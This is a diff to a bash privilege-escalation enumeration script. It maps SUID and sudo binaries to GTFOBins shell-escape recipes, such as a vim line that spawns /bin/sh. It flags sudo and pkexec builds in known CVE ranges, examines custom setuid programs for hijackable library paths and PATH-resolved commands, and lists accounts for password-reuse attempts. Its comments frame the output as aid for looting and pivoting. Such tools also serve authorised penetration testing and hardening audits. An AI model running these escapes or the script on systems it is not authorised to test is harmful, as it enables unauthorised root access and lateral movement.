@@ -290,7 +290,7 @@ is_suid_exploitable() {
     varnishncsa) echo 'file-write'; return 0 ;;
     vi) echo 'file-read,file-write,shell,shell,shell,shell'; return 0 ;;
     vigr) echo 'inherit'; return 0 ;;
-    vim) echo 'file-read'; return 0 ;;
+    vim) echo 'file-read,file-write,shell'; return 0 ;;
     vipw) echo 'inherit'; return 0 ;;
     w3m) echo 'file-read'; return 0 ;;
     watch) echo 'shell,shell'; return 0 ;;
@@ -680,7 +680,7 @@ update-alternatives --force --install /path/to/output-file x /path/to/temp-file 
     varnishncsa) echo 'varnishncsa -g request -q '\''ReqURL ~ "/xxxxxxxxxx"'\'' -F '\''%{yyy}i'\'' -w /path/to/output-file' ;;
     vi) echo 'vi -c '\'':!/bin/sh'\'' /dev/null' ;;
     vigr) echo 'vigr' ;;
-    vim) echo 'vim -c '\'':redir! >/path/to/output-file | echo "DATA" | redir END | q'\''' ;;
+    vim) echo 'vim -c '\'':!/bin/sh'\'' /dev/null' ;;
     vipw) echo 'vipw' ;;
     w3m) echo 'w3m -dump /path/to/input-file' ;;
     watch) echo 'watch -x /bin/sh -p -c '\''reset; exec /bin/sh -p 1>&0 2>&0'\''' ;;
@@ -1142,7 +1142,7 @@ is_sudo_exploitable() {
     varnishncsa) echo 'file-write'; return 0 ;;
     vi) echo 'file-read,file-write,shell,shell,shell,shell'; return 0 ;;
     vigr) echo 'inherit'; return 0 ;;
-    vim) echo 'file-read'; return 0 ;;
+    vim) echo 'file-read,file-write,shell'; return 0 ;;
     vipw) echo 'inherit'; return 0 ;;
     virsh) echo 'command,file-write,file-write'; return 0 ;;
     w3m) echo 'file-read'; return 0 ;;
@@ -1762,7 +1762,7 @@ update-alternatives --force --install /path/to/output-file x /path/to/temp-file 
     varnishncsa) echo 'varnishncsa -g request -q '\''ReqURL ~ "/xxxxxxxxxx"'\'' -F '\''%{yyy}i'\'' -w /path/to/output-file' ;;
     vi) echo 'vi -c '\'':!/bin/sh'\'' /dev/null' ;;
     vigr) echo 'vigr' ;;
-    vim) echo 'vim -c '\'':redir! >/path/to/output-file | echo "DATA" | redir END | q'\''' ;;
+    vim) echo 'vim -c '\'':!/bin/sh'\'' /dev/null' ;;
     vipw) echo 'vipw' ;;
     virsh) echo 'cat >/path/to/temp-file.xml <<EOF
 <domain type='\''kvm'\''>
@@ -1869,6 +1869,14 @@ ME=$(id -un 2>/dev/null || whoami 2>/dev/null)
 MY_GROUPS=$(id -Gn 2>/dev/null)
 MY_UID=$(id -u 2>/dev/null)
 
+# The scan takes a while; look at the process list several times along the way
+# so that a job which runs for a few seconds is still seen.
+PS_SNAPS=""
+ps_snap() {
+    PS_SNAPS=$(printf '%s\n%s\n' "$PS_SNAPS" "$(ps -eo user=,args= 2>/dev/null | cut -c1-400)" | awk 'NF && !seen[$0]++')
+}
+ps_snap
+
 # Running as root: every writable-path check trivially matches and buries the
 # output in noise. Report only what is useful for looting/pivoting instead.
 IS_ROOT=0
@@ -1957,48 +1965,60 @@ ver_lt() {
 # privesc CVE. Whitelisting them outright is how a vulnerable build stays
 # invisible — the same mistake as skipping anything absent from GTFOBins — so
 # the version is actually compared and only an unfixed one is reported.
+# pkg_fixed PACKAGE CVE -> true when the package changelog says the CVE is patched
+pkg_fixed() {
+    local f
+    for f in /usr/share/doc/"$1"/changelog.Debian.gz /usr/share/doc/"$1"/changelog.gz; do
+        [ -r "$f" ] && zcat "$f" 2>/dev/null | grep -q -- "$2" && return 0
+    done
+    command -v rpm >/dev/null 2>&1 && rpm -q --changelog "$1" 2>/dev/null | grep -q -- "$2" && return 0
+    return 1
+}
+
+OLDVER=""
+oldver() { OLDVER="${OLDVER}$1
+"; }
 check_cve_setuid() {
     local b="$1" file="$2" v
     case "$b" in
         pkexec)
-            v=$(pkexec --version 2>/dev/null | grep -oE '[0-9]+\.[0-9]+' | head -1)
+            v=$("$file" --version 2>/dev/null | grep -oE '[0-9]+\.[0-9]+' | head -1)
             [ -n "$v" ] || return 0
             ver_lt "$v" "0.120" || return 0
-            add_finding HIGH "pkexec $v is older than the PwnKit fix (CVE-2021-4034)" \
-                "$file
-polkit fixed this in 0.120. Distros backported the patch without bumping
-this string, so confirm against the package version before relying on it." \
-                "pkexec --version
-dpkg -l policykit-1 2>/dev/null || rpm -q polkit 2>/dev/null
-searchsploit CVE-2021-4034" ;;
+            oldver "pkexec $v: CVE-2021-4034 (PwnKit), if not backported" ;;
         sudo)
-            v=$(sudo --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+(p[0-9]+)?' | head -1)
+            v=$("$file" --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+(p[0-9]+)?' | head -1)
             [ -n "$v" ] || return 0
+            # newer flaws first: they hit current distributions
+            if ! ver_lt "$v" "1.9.14" && ver_lt "$v" "1.9.17p1" && { [ -z "$(pkg_owner "$file")" ] || ! pkg_fixed sudo CVE-2025-32463; }; then
+                add_finding HIGH "sudo $v is in the CVE-2025-32463 range (chroot option, 1.9.14 to 1.9.17)" \
+                    "$file
+Any local user can become root through sudo -R with a crafted nsswitch.conf; no sudo rule is needed.
+Fixed in 1.9.17p1. Backports may have patched this build, so check the package version too." \
+                    "$file --version | head -1
+dpkg -l sudo 2>/dev/null || rpm -q sudo 2>/dev/null"
+            fi
             ver_lt "$v" "1.9.5p2" || return 0
-            add_finding HIGH "sudo $v is older than the Baron Samedit fix (CVE-2021-3156)" \
-                "$file
-Heap overflow in sudoedit reachable by any local user, no sudo rule needed.
-Backports may have patched this build, so check the package version too." \
-                "sudo --version | head -1
-dpkg -l sudo 2>/dev/null || rpm -q sudo 2>/dev/null
-searchsploit CVE-2021-3156" ;;
+            if ! ver_lt "$v" "1.8.8" && ver_lt "$v" "1.9.17p1" && { [ -z "$(pkg_owner "$file")" ] || ! pkg_fixed sudo CVE-2025-32462; }; then
+                add_finding MED "sudo $v is in the CVE-2025-32462 range (host option, 1.8.8 to 1.9.17)" \
+                    "$file
+sudo -h <host> makes rules written for another host apply here. It only matters when sudoers
+has a rule limited to a host name other than ALL or this machine." \
+                    "$file --version | head -1
+grep -rnE '^[^#].*[[:space:]][A-Za-z0-9_.-]+[[:space:]]*=' /etc/sudoers /etc/sudoers.d/ 2>/dev/null | grep -v 'ALL[[:space:]]*='"
+            fi
+            [ -n "$(pkg_owner "$file")" ] && pkg_fixed sudo CVE-2021-3156 && return 0
+            oldver "sudo $v: CVE-2021-3156 (Baron Samedit), if not backported" ;;
         exim|exim4)
-            v=$(exim --version 2>/dev/null | grep -oE '[0-9]+\.[0-9]+' | head -1)
+            v=$("$file" --version 2>/dev/null | grep -oE '[0-9]+\.[0-9]+' | head -1)
             [ -n "$v" ] || return 0
             ver_lt "$v" "4.92" || return 0
-            add_finding HIGH "exim $v is in the CVE-2019-10149 range" \
-                "$file
-Fixed in 4.92. Local command execution as root via a crafted recipient." \
-                "exim --version | head -1
-searchsploit exim $v" ;;
+            oldver "exim $v: CVE-2019-10149 range (4.87 to 4.91 only)" ;;
         ntfs-3g)
-            v=$(ntfs-3g --version 2>&1 | grep -oE '20[0-9]{2}\.[0-9]+(\.[0-9]+)?' | head -1)
+            v=$("$file" --version 2>&1 | grep -oE '20[0-9]{2}\.[0-9]+(\.[0-9]+)?' | head -1)
             [ -n "$v" ] || return 0
             ver_lt "$v" "2017.3.23" || return 0
-            add_finding HIGH "ntfs-3g $v is older than the CVE-2017-0358 fix" \
-                "$file" \
-                "ntfs-3g --version 2>&1 | head -1
-searchsploit ntfs-3g" ;;
+            oldver "ntfs-3g $v: CVE-2017-0358" ;;
     esac
     return 0
 }
@@ -2043,7 +2063,10 @@ fi
 pkg_owner() {
     [ -n "$PKG_MGR" ] || { printf '?'; return; }
     case "$PKG_MGR" in
-        dpkg)   printf '%s' "$PKG_MAP" | grep -F -- ": $1" | head -1 | cut -d: -f1 ;;
+        dpkg)   # usrmerge: dpkg may know /usr/bin/su as /bin/su
+                { printf '%s\n' "$PKG_MAP" | grep -F -- ": $1"
+                  case "$1" in /usr/bin/*|/usr/sbin/*|/usr/lib*) printf '%s\n' "$PKG_MAP" | grep -F -- ": ${1#/usr}" ;; esac
+                } | head -1 | cut -d: -f1 ;;
         rpm)    rpm -qf "$1" 2>/dev/null | grep -vi 'not owned' ;;
         pacman) pacman -Qo "$1" 2>/dev/null | awk '{print $5}' ;;
     esac
@@ -2057,6 +2080,200 @@ is_packaged() {
         pacman) pacman -Qo "$1" >/dev/null 2>&1 ;;
         *)      return 1 ;;
     esac
+}
+
+# ---------- write access, including replace-by-rename ----------
+# A sticky directory only lets you replace entries you own.
+_sticky_blocks() {
+    [ -k "$1" ] || return 1
+    [ -O "$1" ] && return 1
+    { [ -e "$2" ] || [ -L "$2" ]; } && [ ! -O "$2" ] && return 0
+    return 1
+}
+
+# why_writable PATH -> prints why you control what PATH resolves to, or fails.
+# Covers a writable file, a writable directory anywhere above it (the entry
+# can be renamed and recreated), a path that does not exist yet but can be
+# created, and the same again for the symlink-resolved path. Uses the shell's
+# own access test, so group membership and ACLs are taken into account.
+why_writable() {
+    local p="$1" cur parent rp haslink=0
+    [ "$IS_ROOT" -eq 1 ] && return 1
+    case "$p" in /*) ;; *) return 1 ;; esac
+    if [ -e "$p" ] && [ -w "$p" ]; then
+        if [ -d "$p" ]; then printf 'directory is writable by you'; else printf 'file is writable by you'; fi
+        return 0
+    fi
+    cur="$p"
+    while [ "$cur" != "/" ] && [ -n "$cur" ]; do
+        parent=${cur%/*}; [ -z "$parent" ] && parent=/
+        [ -L "$cur" ] && haslink=1
+        if [ ! -e "$cur" ] && [ ! -L "$cur" ]; then
+            if [ -d "$parent" ] && [ -w "$parent" ]; then
+                printf 'does not exist, and %s is writable by you (it can be created)' "$parent"
+                return 0
+            fi
+        elif [ -d "$parent" ] && [ -w "$parent" ] && ! _sticky_blocks "$parent" "$cur"; then
+            printf '%s is writable by you, so %s can be replaced' "$parent" "$cur"
+            return 0
+        fi
+        cur="$parent"
+    done
+    if [ "$haslink" -eq 1 ] && [ -z "${2:-}" ]; then
+        rp=$(readlink -f "$p" 2>/dev/null)
+        if [ -n "$rp" ] && [ "$rp" != "$p" ]; then
+            why_writable "$rp" nofollow && { printf ' (via symlink target %s)' "$rp"; return 0; }
+        fi
+    fi
+    return 1
+}
+
+# Looks like something that gets executed or loaded rather than read as data.
+is_execish() {
+    case "$1" in
+        *.sh|*.bash|*.py|*.pl|*.rb|*.php|*.js|*.lua|*.so|*.so.*|*.service|*.timer|*.rules|*.conf|*.env) return 0 ;;
+    esac
+    [ -f "$1" ] && [ -x "$1" ] && return 0
+    [ -e "$1" ] || return 1
+    return 1
+}
+
+# awk program: print "PATH<TAB>LINE" for every absolute path on a non-comment line
+ABS_AWK='
+/^[ \t]*#/ { next }
+{
+    s = $0; gsub(/\047/, "\"", s)
+    while (match(s, /(^|[ \t"=:;|&(<>,`{\[])\/[A-Za-z0-9._@+\/-]+/)) {
+        t = substr(s, RSTART, RLENGTH); sub(/^[^\/]/, "", t)
+        s = substr(s, RSTART + RLENGTH)
+        sub(/[.,\/]+$/, "", t)
+        if (t ~ /^\/\// || length(t) < 2) continue
+        if (!seen[t]++) print t "\t" $0
+    }
+}'
+
+# ---------- recognise a binary that is not called by its usual name ----------
+# norm_name NAME TABLE_FN -> the GTFOBins name it corresponds to, if any
+norm_name() {
+    local n="$1" fn="$2" s
+    "$fn" "$n" >/dev/null 2>&1 && { printf '%s' "$n"; return 0; }
+    s=$(printf '%s' "$n" | sed -E 's/[0-9.]+$//')
+    [ -n "$s" ] && [ "$s" != "$n" ] && "$fn" "$s" >/dev/null 2>&1 && { printf '%s' "$s"; return 0; }
+    return 1
+}
+
+# identify_binary FILE TABLE_FN -> "name<TAB>how". A renamed copy of find or
+# python is still find or python, so compare by link target and by content
+# before falling back to a guess from the file name.
+identify_binary() {
+    local f="$1" fn="$2" b rl cb t size c tok
+    b=${f##*/}
+    rl=$(readlink -f "$f" 2>/dev/null); cb=${rl##*/}
+    if [ -n "$cb" ] && [ "$cb" != "$b" ] && t=$(norm_name "$cb" "$fn"); then
+        printf '%s\tlinks to %s' "$t" "$rl"; return 0
+    fi
+    size=$(stat -c %s "$f" 2>/dev/null)
+    if [ -n "$size" ] && [ "$size" -gt 0 ] 2>/dev/null; then
+        while IFS= read -r c; do
+            [ -n "$c" ] && [ "$c" != "$f" ] || continue
+            cmp -s "$c" "$f" 2>/dev/null || continue
+            if t=$(norm_name "${c##*/}" "$fn"); then
+                printf '%s\tidentical copy of %s' "$t" "$c"; return 0
+            fi
+        done < <(find /usr/bin /usr/sbin /usr/local/bin -maxdepth 1 -type f -size "${size}c" 2>/dev/null | head -20)
+    fi
+    for tok in $(printf '%s' "$b" | tr '._-' '   '); do
+        [ "${#tok}" -ge 3 ] || continue
+        if t=$(norm_name "$tok" "$fn"); then
+            printf '%s\tguessed from the file name' "$t"; return 0
+        fi
+    done
+    return 1
+}
+
+# recipe_for PATH NAME RECIPE -> recipe with the real path instead of the bare
+# name, when the binary is not what "NAME" resolves to through PATH
+recipe_for() {
+    local file="$1" name="$2" r="$3"
+    if [ "$(command -v "$name" 2>/dev/null)" != "$file" ]; then
+        case "$r" in "$name "*) r="$file ${r#"$name "}" ;; "$name") r="$file" ;; esac
+    fi
+    printf '%s' "$r"
+}
+
+# elf_notes FILE -> lines describing loader and PATH weaknesses of a custom
+# setuid program. Reads the file only (readelf/strings); it is never executed.
+LDCACHE=""
+elf_notes() {
+    local f="$1" dyn rp d r lib lp strs cmds origin
+    head -c 4 "$f" 2>/dev/null | grep -q 'ELF' || return 0
+    if command -v readelf >/dev/null 2>&1; then
+        dyn=$(readelf -d "$f" 2>/dev/null)
+        origin=$(dirname "$(readlink -f "$f" 2>/dev/null)")
+        rp=$(printf '%s\n' "$dyn" | grep -E '\((RPATH|RUNPATH)\)' | sed -E 's/.*\[(.*)\].*/\1/' | tr ':' '\n')
+        while IFS= read -r d; do
+            [ -n "$d" ] || continue
+            d=${d//\$ORIGIN/$origin}; d=${d//\$\{ORIGIN\}/$origin}
+            case "$d" in
+                /*) d=$(readlink -m "$d" 2>/dev/null || printf '%s' "$d")
+                    r=$(why_writable "$d") && printf 'library search path %s (RPATH/RUNPATH): %s\n' "$d" "$r" ;;
+                *)  printf 'library search path "%s" (RPATH/RUNPATH) is relative: resolved from the directory it is started in\n' "$d" ;;
+            esac
+        done <<< "$rp"
+        [ -n "$LDCACHE" ] || LDCACHE=$(ldconfig -p 2>/dev/null)
+        while IFS= read -r lib; do
+            [ -n "$lib" ] || continue
+            lp=$(printf '%s\n' "$LDCACHE" | awk -v l="$lib" '$1==l {print $NF; exit}')
+            [ -n "$lp" ] || continue
+            r=$(why_writable "$lp") && printf 'loads library %s: %s\n' "$lp" "$r"
+        done <<< "$(printf '%s\n' "$dyn" | grep '(NEEDED)' | sed -E 's/.*\[(.*)\].*/\1/')"
+    fi
+    strs=$( { strings -n 3 "$f" 2>/dev/null || grep -aoE '[[:print:]]{3,}' "$f" 2>/dev/null; } | head -5000)
+    if printf '%s\n' "$strs" | grep -qxE 'strcpy|strcat|sprintf|gets|scanf|__isoc99_scanf|vsprintf'; then
+        printf 'uses unbounded copy functions (%s)%s\n' \
+            "$(printf '%s\n' "$strs" | grep -xE 'strcpy|strcat|sprintf|gets|scanf|__isoc99_scanf|vsprintf' | sort -u | tr '\n' ' ')" \
+            "$(printf '%s\n' "$strs" | grep -q '__stack_chk_fail' || printf ' and has no stack protector')"
+    fi
+    local ex=0 ap n=0
+    printf '%s\n' "$strs" | grep -qxE 'system|popen|execl|execle|execlp|execv|execve|execvp|execvpe|posix_spawn|posix_spawnp|dlopen' && ex=1
+    # absolute paths named inside the program that you can create or change
+    while IFS= read -r ap; do
+        [ -n "$ap" ] || continue
+        case "$ap" in
+            /lib/*|/lib32/*|/lib64/*|/usr/*|/proc/*|/dev/*|/sys/*|/bin/*|/sbin/*|/etc/ld.so*|*%*|*/|"$f") continue ;;
+        esac
+        [ -d "$ap" ] && continue
+        r=$(why_writable "$ap") || continue
+        if [ "$ex" -eq 1 ]; then
+            printf 'uses the path %s: %s\n    it also calls system()/exec*(): if this is what it runs or loads, your file runs with its rights\n' "$ap" "$r"
+        else
+            printf 'opens the path %s: %s\n' "$ap" "$r"
+        fi
+        n=$((n + 1)); [ "$n" -ge 4 ] && break
+    done <<< "$(printf '%s\n' "$strs" | grep -oE '/[A-Za-z0-9_.@+-]+(/[A-Za-z0-9_.@+-]+)+' | awk '!s[$0]++' | head -40)"
+    if printf '%s\n' "$strs" | grep -qxE 'system|popen|execlp|execvp|execvpe'; then
+        # every string that starts with a word found through PATH is a command it may run
+        cmds=$(printf '%s\n' "$strs" | grep -E '^[a-z][a-z0-9_.+-]{1,24}( |$)' | grep -vE '^(lib|ld-|GLIBC|GCC|crt|main|stdin|stdout|stderr|exit|free|read|write|open|close|printf|puts|system|popen|setuid|setgid)' \
+            | awk '!seen[$1]++' | head -40 | while IFS= read -r cl; do
+                cw=${cl%% *}
+                case "$(command -v "$cw" 2>/dev/null)" in /*) printf '%s\n' "$cl" ;; esac
+            done | head -6)
+        if [ -n "$cmds" ]; then
+            printf 'runs commands through system()/exec*p() without a path, so they resolve through your PATH:\n'
+            printf '%s\n' "$cmds" | sed 's/^/    /'
+        fi
+    fi
+}
+
+# Accounts a recovered password is worth trying on.
+LOGIN_USERS=$(awk -F: '$7 !~ /(nologin|false|sync|shutdown|halt)$/ && $7 != "" {print $1}' /etc/passwd 2>/dev/null | grep -vx "$ME" | tr '\n' ' ')
+ADMIN_MEMBERS=$(for g in sudo wheel admin docker lxd; do
+    m=$(awk -F: -v g="$g" '$1==g && $4!="" {print $4}' /etc/group 2>/dev/null)
+    [ -n "$m" ] && printf '%s: %s; ' "$g" "$m"
+done)
+reuse_hint() {
+    printf 'Passwords get reused. Try it for your own account (%s: su, sudo -l) and for the accounts with a login shell: %s' "$ME" "$LOGIN_USERS"
+    [ -n "$ADMIN_MEMBERS" ] && printf '\nAdmin group members: %s' "$ADMIN_MEMBERS"
 }
 
 # Resolve a path from a crontab line to a real, writable, regular file.
@@ -2096,28 +2313,86 @@ ALL_SETUID_PATHS=$(printf '%s\n%s\n' "$SUID_CACHE" "$SGID_CACHE" \
     | awk 'NF>0 {print $NF}' | sort -u)
 if [ "$PKG_MGR" = dpkg ] && [ -n "$ALL_SETUID_PATHS" ]; then
     # shellcheck disable=SC2086
-    PKG_MAP=$(printf '%s\n' "$ALL_SETUID_PATHS" | xargs -r dpkg -S 2>/dev/null)
+    PKG_MAP=$(printf '%s\n' "$ALL_SETUID_PATHS" | awk '{print} /^\/usr\/(bin|sbin|lib)/ {print substr($0, 5)}' \
+        | xargs -r dpkg -S 2>/dev/null)
 fi
 
 UNTRIAGED=""
 
-# triage_setuid PATH SUID|SGID OWNER-OR-GROUP
+# What an SGID group is good for, so the finding says why it matters.
+group_meaning() {
+    case "$1" in
+        shadow) printf 'group shadow can read /etc/shadow (all password hashes)' ;;
+        disk)   printf 'group disk has raw access to the disks' ;;
+        root)   printf 'group root reaches every group-root readable/writable file' ;;
+        docker|lxd) printf 'group %s controls root containers' "$1" ;;
+        adm)    printf 'group adm can read the system logs' ;;
+        staff)  printf 'group staff can write under /usr/local, which is in root'"'"'s PATH' ;;
+        tty)    printf 'group tty can write to other users'"'"' terminals' ;;
+        mail)   printf 'group mail can read and write mail spools' ;;
+        kmem)   printf 'group kmem can read kernel memory' ;;
+    esac
+}
+
+# triage_setuid PATH SUID|SGID OWNER-OR-GROUP [PERMS]
 triage_setuid() {
-    local file="$1" kind="$2" ident="$3"
-    local b stripped ver funcs sfuncs sev pkg cmd signals n
+    local file="$1" kind="$2" ident="$3" perms="${4:-}"
+    local b stripped ver funcs sfuncs sev pkg cmd signals n id name how notes title detail magic gm
 
     b=$(basename "$file")
+    # The bit does nothing on a file that cannot be executed or is not a program.
+    case "$perms" in
+        *[xst]*|'') ;;
+        *) UNTRIAGED="${UNTRIAGED}${file}  [$kind bit on a non-executable file]
+"; return ;;
+    esac
+    if [ -r "$file" ]; then
+        magic=$(head -c 4 "$file" 2>/dev/null | tr -d '\0')
+        case "$magic" in
+            *ELF*|'#!'*) ;;
+            *) UNTRIAGED="${UNTRIAGED}${file}  [$kind bit on a file that is not a program]
+"; return ;;
+        esac
+    fi
+
+    pkg=$(pkg_owner "$file")
     # Runs before the whitelist: a stock binary can still be a vulnerable one.
     [ "$kind" = SUID ] && check_cve_setuid "$b" "$file"
-    is_default_setuid "$b" && return
-    [ "$kind" = SGID ] && is_default_sgid "$b" && return
+    # The whitelist only holds for the packaged binary. A second sudo or
+    # pkexec built from source somewhere else is not the distro's.
+    if [ -n "$pkg" ]; then
+        is_default_setuid "$b" && return
+        [ "$kind" = SGID ] && is_default_sgid "$b" && return
+    fi
+    gm=""
+    [ "$kind" = SGID ] && gm=$(group_meaning "$ident")
 
-    # 1. Exact GTFOBins entry: known recipe, keep its full severity.
+    # 1. GTFOBins entry, by name or by what the file really is.
+    name=""; how=""
     if funcs=$(is_suid_exploitable "$b"); then
+        name="$b"
+    elif id=$(identify_binary "$file" is_suid_exploitable); then
+        name=${id%%$'\t'*}; how=${id#*$'\t'}
+        funcs=$(is_suid_exploitable "$name")
+    fi
+    if [ -n "$name" ]; then
         sev=$(sev_for_funcs "$funcs")
+        case "$how" in guessed*) [ "$sev" = CRIT ] && sev=HIGH ;; esac
         [ "$kind" = SGID ] && sev=$(sgid_sev "$sev" "$ident")
-        cmd=$(realize "$(get_suid_exploit "$b")")
-        add_finding "$sev" "$kind $b runs as $ident" "$file  ($funcs)" "$cmd"
+        cmd=$(recipe_for "$file" "$name" "$(realize "$(get_suid_exploit "$name")")")
+        if [ -z "$how" ]; then
+            title="$kind $b runs as $ident"
+            detail="$file  ($funcs)"
+        else
+            title="$kind $b is '$name' under another name, runs as $ident"
+            detail="$file  ($funcs)
+identified as $name: $how"
+        fi
+        [ -z "$pkg" ] && detail="$detail
+not owned by any package (placed here by hand)"
+        [ -n "$gm" ] && detail="$detail
+$gm"
+        add_finding "$sev" "$title" "$detail" "$cmd"
         return
     fi
 
@@ -2125,8 +2400,7 @@ triage_setuid() {
     #    screen-4.5.0 used to be dropped silently. Score three signals.
     stripped=$(strip_version "$b")
     ver=$(name_version "$b")
-    pkg=$(pkg_owner "$file")
-    signals=""; n=0
+    signals=""; n=0; cpath=""
 
     if [ -z "$pkg" ]; then
         signals="NO-PACKAGE"; n=$((n + 1))
@@ -2137,8 +2411,14 @@ triage_setuid() {
     if sfuncs=$(is_suid_exploitable "$stripped"); then
         signals="${signals:+$signals, }CHECK-GTFOBINS($stripped)"; n=$((n + 1))
     fi
+    # setuid programs belong in the system directories
+    case "$file" in
+        /home/*|/tmp/*|/var/tmp/*|/dev/shm/*|/opt/*|/srv/*|/var/www/*|/root/*|/mnt/*|/media/*|*/.*/*)
+            [ -z "$pkg" ] && { signals="${signals:+$signals, }UNUSUAL-LOCATION"; n=$((n + 1)); } ;;
+    esac
 
-    if [ "$n" -eq 0 ]; then
+    # a versioned file name is normal for packaged helpers (libfoo-1.2/helper)
+    if [ "$n" -eq 0 ] || { [ -n "$pkg" ] && [ "$signals" = VERSION-IN-NAME ]; }; then
         UNTRIAGED="${UNTRIAGED}${file}  [pkg: ${pkg:-none}]
 "
         return
@@ -2149,35 +2429,69 @@ triage_setuid() {
         2) sev=HIGH ;;
         *) sev=MED  ;;
     esac
+
+    # A home-made setuid program: look at how it finds its libraries and
+    # the commands it runs. Static inspection only, it is not executed.
+    notes=$(elf_notes "$file" 2>/dev/null)
+    if [ -n "$notes" ]; then
+        case "$notes" in
+            *"library"*|*"uses the path "*) sev=CRIT ;;
+            *) [ "$sev" = MED ] && sev=HIGH ;;
+        esac
+    fi
+    ctitle="$kind $b is not a stock binary, runs as $ident"
+    case "$notes" in *"uses the path "*)
+        cpath=$(printf '%s\n' "$notes" | sed -n 's/^uses the path \([^:]*\):.*/\1/p' | head -1)
+        ctitle="$kind $b (custom, runs as $ident) uses $cpath, which you control" ;;
+    esac
+    # root-owned, not from a package: that alone makes it the first thing to look at
+    if [ "$kind" = SUID ] && [ "$ident" = root ] && [ -z "$pkg" ] && [ "$sev" = MED ]; then sev=HIGH; fi
+    xnote="you can execute it"
+    if [ ! -x "$file" ]; then
+        xg=$(stat -c %G "$file" 2>/dev/null)
+        xnote="you cannot execute it yourself: only its owner and group $xg ($(awk -F: -v g="$xg" '$1==g {print $4}' /etc/group 2>/dev/null))"
+        [ "$sev" = CRIT ] && sev=HIGH
+    fi
+    [ "$(cat /proc/sys/kernel/randomize_va_space 2>/dev/null)" = 0 ] && xnote="$xnote; ASLR is switched off on this system"
     [ "$kind" = SGID ] && sev=$(sgid_sev "$sev" "$ident")
 
-    cmd="searchsploit ${stripped}${ver:+ $ver}
-$file --version 2>/dev/null || $file -v 2>/dev/null"
+    cmd="ls -l $file
+strings $file | head -60"
+    [ -n "$cpath" ] && case "$notes" in *"uses the path "*) cmd="ls -l $file
+strings $file | grep -nE '^/|system|exec|popen'
+ls -ld $cpath $(dirname "$cpath")" ;; esac
+    [ -n "$ver" ] && cmd="$cmd
+searchsploit ${stripped} $ver"
     if [ -n "$sfuncs" ]; then
         cmd="${cmd}
 # GTFOBins has a recipe for '$stripped' — verify it applies to this build:
-$(realize "$(get_suid_exploit "$stripped")")"
+$(recipe_for "$file" "$stripped" "$(realize "$(get_suid_exploit "$stripped")")")"
     fi
 
-    add_finding "$sev" "$kind $b is not a stock binary" \
-        "$file
-runs as: $ident
-signals: $signals" \
+    add_finding "$sev" "$ctitle" \
+        "$(ls -l "$file" 2>/dev/null || printf '%s' "$file")
+signals: $signals
+$xnote${gm:+
+$gm}${notes:+
+$notes}
+A custom $kind program: check what it does with its arguments, which files it opens,
+and how it finds the commands and libraries it uses." \
         "$cmd"
 }
 
 while IFS= read -r entry; do
     [ -z "$entry" ] && continue
-    triage_setuid "$(echo "$entry" | awk '{print $NF}')" SUID "$(echo "$entry" | awk '{print $3}')"
+    triage_setuid "$(echo "$entry" | awk '{print $NF}')" SUID "$(echo "$entry" | awk '{print $3}')" "$(echo "$entry" | awk '{print $1}')"
 done <<< "$SUID_CACHE"
 
 while IFS= read -r entry; do
     [ -z "$entry" ] && continue
-    triage_setuid "$(echo "$entry" | awk '{print $NF}')" SGID "$(echo "$entry" | awk '{print $4}')"
+    triage_setuid "$(echo "$entry" | awk '{print $NF}')" SGID "$(echo "$entry" | awk '{print $4}')" "$(echo "$entry" | awk '{print $1}')"
 done <<< "$SGID_CACHE"
 
 # SUID owned by a non-root user = lateral movement, grouped into one finding
-SUID_LATERAL=$(echo "$SUID_CACHE" | awk -v me="$ME" '$3!="root" && $3!=me && NF>0 {print $3":"$4"  "$NF}')
+SUID_LATERAL=$(echo "$SUID_CACHE" | awk -v me="$ME" '$3!="root" && $3!=me && NF>0 {print $3":"$4"  "$NF}' | while IFS= read -r sl; do
+    is_packaged "${sl##* }" || printf '%s\n' "$sl"; done)
 if [ -n "$SUID_LATERAL" ]; then
     add_finding MED "SUID binaries owned by other users (lateral movement)" \
         "$(printf '%s\n' "$SUID_LATERAL" | cap_list 10)" ""
@@ -2192,34 +2506,66 @@ if [ -n "$UNTRIAGED" ]; then
 fi
 
 # =========================== CAPABILITIES ===========================
+cap_why() {
+    case "$1" in
+        *cap_setuid*|=*)       printf 'cap_setuid: the program can switch to uid 0' ;;
+        *cap_setgid*)          printf 'cap_setgid: the program can switch to any group (shadow, disk, root)' ;;
+        *cap_dac_override*)    printf 'cap_dac_override: ignores file permissions for reading and writing' ;;
+        *cap_dac_read_search*) printf 'cap_dac_read_search: reads any file regardless of permissions' ;;
+        *cap_sys_admin*)       printf 'cap_sys_admin: mount, namespaces and much more; close to root' ;;
+        *cap_sys_ptrace*)      printf 'cap_sys_ptrace: can attach to and control root processes' ;;
+        *cap_sys_module*)      printf 'cap_sys_module: can load kernel modules' ;;
+        *cap_setfcap*)         printf 'cap_setfcap: can give any capability to any file' ;;
+        *cap_chown*)           printf 'cap_chown: can change the owner of any file' ;;
+        *cap_fowner*)          printf 'cap_fowner: can chmod any file' ;;
+        *cap_sys_rawio*)       printf 'cap_sys_rawio: raw access to memory and disks' ;;
+        *cap_bpf*|*cap_perfmon*) printf 'cap_bpf/cap_perfmon: can load eBPF programs into the kernel' ;;
+        *cap_net_raw*|*cap_net_admin*) printf 'network capability: sniffing or reconfiguring the network' ;;
+        *) return 1 ;;
+    esac
+}
+
 CAP_OUTPUT=""
 if command -v getcap &>/dev/null; then
     CAP_OUTPUT=$(timeout 20 getcap -r / 2>/dev/null | grep -v '/snap/')
     while IFS= read -r line; do
         [ -z "$line" ] && continue
-        file=$(echo "$line" | awk '{print $1}')
-        caps=$(echo "$line" | sed 's/^.* = //')
+        # old libcap prints "file = caps", new libcap prints "file caps"
+        file=${line%% *}
+        caps=${line#"$file"}; caps=${caps# = }; caps=${caps# }
         b=$(basename "$file")
-        funcs=$(is_cap_exploitable "$b") || continue
-        cmd=$(realize "$(get_cap_exploit "$b")")
-        add_finding CRIT "CAP $b has $caps" "$file" "$cmd"
-    done <<< "$CAP_OUTPUT"
-
-    # cap_setuid / cap_dac_read_search on anything = root, even without a GTFOBins entry
-    while IFS= read -r line; do
-        [ -z "$line" ] && continue
-        file=$(echo "$line" | awk '{print $1}')
-        caps=$(echo "$line" | sed 's/^.* = //')
-        b=$(basename "$file")
-        is_cap_exploitable "$b" >/dev/null && continue
-        case "$caps" in
-            *cap_setuid*|*cap_dac_read_search*|*cap_dac_override*|*cap_sys_admin*|*cap_sys_ptrace*)
-                add_finding HIGH "CAP $b has $caps (no GTFOBins recipe)" \
